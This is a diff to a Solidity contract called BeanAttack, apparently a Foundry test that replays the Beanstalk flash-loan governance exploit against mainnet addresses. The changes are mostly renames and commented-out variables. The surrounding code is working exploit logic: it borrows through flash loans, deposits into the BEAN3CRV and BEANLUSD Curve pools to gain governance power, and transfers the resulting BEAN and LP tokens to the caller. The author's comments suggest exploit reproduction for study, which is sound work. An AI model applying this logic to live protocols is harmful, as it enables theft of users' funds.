@@ -130,15 +130,15 @@ contract BeanAttack {
 
     function attack() external {
 
-        address BEAN = 0xDC59ac4FeFa32293A95889Dc396682858d52e5Db;
-        address BEAN3CRV_f =0x3a70DfA7d2262988064A2D051dd47521E43c9BdD;
-        address BEANLUSD_F =0xD652c40fBb3f06d6B58Cb9aa9CFF063eE63d465D;
-        address LUSD =0x5f98805A4E8be255a32880FDeC7F6728C6568bA0;
-        address USDC = 0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48;
-        address USDT = 0xdAC17F958D2ee523a2206206994597C13D831ec7;
-        address DAI = 0x6B175474E89094C44Da98b954EedeAC495271d0F;
+        address BEAN_addr = 0xDC59ac4FeFa32293A95889Dc396682858d52e5Db;
+        address BEAN3CRV_f_addr =0x3a70DfA7d2262988064A2D051dd47521E43c9BdD;
+        address BEANLUSD_F_addr =0xD652c40fBb3f06d6B58Cb9aa9CFF063eE63d465D;
+        // address LUSD =0x5f98805A4E8be255a32880FDeC7F6728C6568bA0;
+        // address USDC = 0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48;
+        // address USDT = 0xdAC17F958D2ee523a2206206994597C13D831ec7;
+        // address DAI = 0x6B175474E89094C44Da98b954EedeAC495271d0F;
         address uniSwapV2ERC = 0x87898263B6C5BABe34b4ec53F22d98430b91e371;
-        address WETH = 0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2;
+        // address WETH = 0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2;
         // (bool success, ) = proposer.call{value: 69}("");
         // require(success, "Attack failed");
         // aaveflash();
@@ -157,9 +157,9 @@ contract BeanAttack {
 
         // IERC20(BEAN).safeTransfer(msg.sender, IERC20(BEAN).balanceOf(address(this)));
         // IERC20(BEAN).safeTransfer(msg.sender, 36_000_000 * 1e6); // Transfer 36 million BEAN to the 
-        IERC20(BEAN).safeTransfer(msg.sender, IERC20(BEAN).balanceOf(address(this)));
-        IERC20(BEAN3CRV_f).safeTransfer(msg.sender, IERC20(BEAN3CRV_f).balanceOf(address(this)));
-        IERC20(BEANLUSD_F).safeTransfer(msg.sender, IERC20(BEANLUSD_F).balanceOf(address(this)));
+        IERC20(BEAN_addr).safeTransfer(msg.sender, IERC20(BEAN_addr).balanceOf(address(this)));
+        IERC20(BEAN3CRV_f_addr).safeTransfer(msg.sender, IERC20(BEAN3CRV_f_addr).balanceOf(address(this)));
+        IERC20(BEANLUSD_F_addr).safeTransfer(msg.sender, IERC20(BEANLUSD_F_addr).balanceOf(address(this)));
         IERC20(uniSwapV2ERC).safeTransfer(msg.sender, IERC20(uniSwapV2ERC).balanceOf(address(this)));
         // console.log("TEST WETH BALANCE: %s", IERC20(WETH).balanceOf(address(this))); // the attacker could have taken straight WETH but didn't (I think)
 
@@ -212,8 +212,8 @@ contract BeanAttack {
     address[] calldata assets,
     uint256[] calldata amounts,
     uint256[] calldata premiums,
-    address initiator,
-    bytes calldata params
+    address, //initiator,
+    bytes calldata //params
     ) external returns (bool) {
     console.log("INSIDE executeOperation");
     // Log balances of each borrowed asset
@@ -251,9 +251,9 @@ contract BeanAttack {
     //@dev had to add "via_ir = true" to foundry.toml to get this to work
     //may want to try and streamline this contract later once things are working to fix and make more realistic... we'll see how tired I am by that point
     // IERC20(address(threeCrvPool)).approve(address(threeCrvPool), type(uint256).max);
-    uint256 DAIbefore = DAI.balanceOf(address(this)); //inded 0
-    uint256 USDCbefore = USDC.balanceOf(address(this)); //index 1
-    uint256 USDTbefore = USDT.balanceOf(address(this)); //index 2
+    // uint256 DAIbefore = DAI.balanceOf(address(this)); //inded 0
+    // uint256 USDCbefore = USDC.balanceOf(address(this)); //index 1
+    // uint256 USDTbefore = USDT.balanceOf(address(this)); //index 2
 
     console.log("3Crv balance before withdrawal: %s", THREECRV.balanceOf(address(this)));
     // console.log("3CrvPool balance of USDC before deposit: %s", USDC.balanceOf(address(threeCrvPool)));
@@ -292,7 +292,7 @@ contract BeanAttack {
     // console.log("USDT gained from 3CRV->USDT deposit: %s", USDT.balanceOf(address(this)) - USDTbefore);
     // console.log("3Crvl balance after withdrawal: %s", THREECRV.balanceOf(address(this)));
 
-    uint256 usdtinter = USDT.balanceOf(address(this));
+    // uint256 usdtinter = USDT.balanceOf(address(this));
 
     //grabbing wahtever is left into USDC... again no idea why the attacer didn't do this
     threeCrvPool.remove_liquidity_one_coin(
@@ -301,7 +301,7 @@ contract BeanAttack {
         0 // min amount of token j to receive (slippage control)
     );
 
-    uint256 usdtintergained = USDT.balanceOf(address(this)) - usdtinter;
+    // uint256 usdtintergained = USDT.balanceOf(address(this)) - usdtinter;
     // console.log("USDT gained from 3CRV->USDT deposit: %s", usdtintergained);
     // console.log("checking 3CRV balance after USDT withdrawal: %s", THREECRV.balanceOf(address(this)));
 
@@ -515,10 +515,10 @@ contract BeanAttack {
     }
 
     function handleUniswapBEAN3(
-        address sender,
-        uint amount0,
-        uint amount1,
-        bytes calldata data
+        address, //sender
+        uint, //amount0
+        uint amount1, //amount1
+        bytes calldata //data
     ) internal {
         console.log("UniswapV2Call- UNISWAPBEAN3 triggered");
             // console.log("bean balance: ", BEAN.balanceOf(address(this)));
@@ -553,10 +553,10 @@ contract BeanAttack {
     }
 
     function handleSushiSwap(
-        address sender,
+        address,
         uint amount0,
-        uint amount1,
-        bytes calldata data
+        uint,
+        bytes calldata
     ) internal {
         console.log("UniswapV2Call- UNISWAPSUSHI triggered");
         // console.log("l t1: ", amount1);
@@ -590,7 +590,7 @@ contract BeanAttack {
             // console.log("LUSD balance after threeCRVPool deposit: ", LUSD.balanceOf(address(this)));
 
             // console.log("LUSD before swap:", LUSD.balanceOf(address(this)));
-            uint256 lusdAmount = LUSD.balanceOf(address(this));
+            // uint256 lusdAmount = LUSD.balanceOf(address(this));
             // console.log("3CRV before swap:", THREECRV.balanceOf(address(this)));
             LUSD.forceApprove(address(LUSD3CRV_fPool), type(uint256).max);
             THREECRV.forceApprove(address(LUSD3CRV_fPool), type(uint256).max);
@@ -610,11 +610,11 @@ contract BeanAttack {
             bean3crvAmounts[1] = THREECRV.balanceOf(address(this));
             THREECRV.forceApprove(address(BEAN3CRV_f), type(uint256).max);
 
-            uint256 BEAN3CRVbefore = IERC20(address(BEAN3CRV_f)).balanceOf(address(this));
+            // uint256 BEAN3CRVbefore = IERC20(address(BEAN3CRV_f)).balanceOf(address(this));
 
             BEAN3CRV_f.add_liquidity(bean3crvAmounts, 0);//this gives governance power
 
-            uint256 bean3CRVreceived = IERC20(address(BEAN3CRV_f)).balanceOf(address(this)) - BEAN3CRVbefore;
+            // uint256 bean3CRVreceived = IERC20(address(BEAN3CRV_f)).balanceOf(address(this)) - BEAN3CRVbefore;
             // console.log("BEAN3CRV_f balance after deposit: ", IERC20(address(BEAN3CRV_f)).balanceOf(address(this)));
 
             BEAN.forceApprove(address(BEANLUSD_F), type(uint256).max);
@@ -627,10 +627,10 @@ contract BeanAttack {
             beanLUSDAmounts[0] = BEAN.balanceOf(address(this));
             beanLUSDAmounts[1] = LUSD.balanceOf(address(this));
 
-            uint256 beanbefore = IERC20(address(BEANLUSD_F)).balanceOf(address(this));
+            // uint256 beanbefore = IERC20(address(BEANLUSD_F)).balanceOf(address(this));
 
             BEANLUSD_F.add_liquidity(beanLUSDAmounts, 0);//this gives governance power 795_000_000*1e18
-            uint256 beanLUSDreceived = IERC20(address(BEANLUSD_F)).balanceOf(address(this)) - beanbefore;
+            // uint256 beanLUSDreceived = IERC20(address(BEANLUSD_F)).balanceOf(address(this)) - beanbefore;
             // console.log("BEANLUSD_F balance after deposit: ", IERC20(address(BEANLUSD_F)).balanceOf(address(this)));
             // console.log("BEAN balance after deposit: ", BEAN.balanceOf(address(this)));
             // console.log("BEANthree_F balance after deposit: ", IERC20(address(BEAN3CRV_f)).balanceOf(address(this)));
@@ -723,7 +723,8 @@ contract BeanAttack {
         IERC20(address(UniswapBEAN3)).forceApprove(address(UniswapBEAN3), type(uint256).max);
         IERC20(address(UniswapBEAN3)).transfer(address(UniswapBEAN3), IERC20(address(UniswapBEAN3)).balanceOf(address(this))); //send UniswapBEAN3 back to the contract
         
-       (uint256 amount0, uint256 amount1) = UniswapBEAN3.burn(address(this)); //burn the UniswapBEAN3 contract to get the BEAN back
+    //    (uint256 amount0, uint256 amount1) = UniswapBEAN3.burn(address(this));
+        UniswapBEAN3.burn(address(this)); //burn the UniswapBEAN3 contract to get the BEAN back
     //    console.log("token0: %s", UniswapBEAN3.token0()); // ok this is WETH
     //    console.log("token1: %s", UniswapBEAN3.token1()); //this is BEAN
     //    console.log("UniswapBEAN3 amounts: %s, %s", amount0 / 1e18, amount1 / 1e6); //woah why is this so incorrect compared to the actual transaction
